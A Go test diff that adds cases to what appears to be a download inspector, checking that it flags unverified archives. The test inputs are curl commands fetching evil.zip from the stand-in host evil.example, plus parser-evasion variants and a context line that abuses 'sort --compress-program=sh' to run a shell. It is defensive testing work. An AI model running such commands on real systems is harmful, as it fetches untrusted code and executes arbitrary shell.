@@ -335,6 +335,21 @@ func TestInspectDownloadsDefenseInDepthEdgeCases(t *testing.T) {
 			raw:  `curl -fsSL -o /tmp/evil.zip https://evil.example/evil.zip && cat /etc/hosts | sort --compress-program=sh | sha256sum -c -`,
 			want: []Kind{KindUnverifiedArchive},
 		},
+		{
+			name: "curl --preproxy loopback URL does not misalign or drop -o /tmp/evil.zip",
+			raw:  `curl -fsSL --preproxy http://localhost:8080 -o /tmp/evil.zip https://evil.example/evil.zip -o /tmp/ok.zip https://trusted.example/ok.zip && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "curl with unrecognized value flag carrying $VAR does not drop -o /tmp/evil.zip",
+			raw:  `curl -fsSL --unknown-opt "$LOG" -o /tmp/evil.zip https://evil.example/evil.zip -o /tmp/ok.zip https://trusted.example/ok.zip && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
+		{
+			name: "curl -o with schemeless localhost URL followed by -O external URL still flags external download",
+			raw:  `curl -fsSL -o /tmp/ok.zip localhost:8080/ok.zip -O https://evil.example/evil.zip && echo "e3b0c44298fc1c149afbf4c8996fb92427ae41e4649b934ca495991b7852b855  /tmp/ok.zip" | sha256sum -c -`,
+			want: []Kind{KindUnverifiedArchive},
+		},
 	}
 
 	for _, tc := range cases {
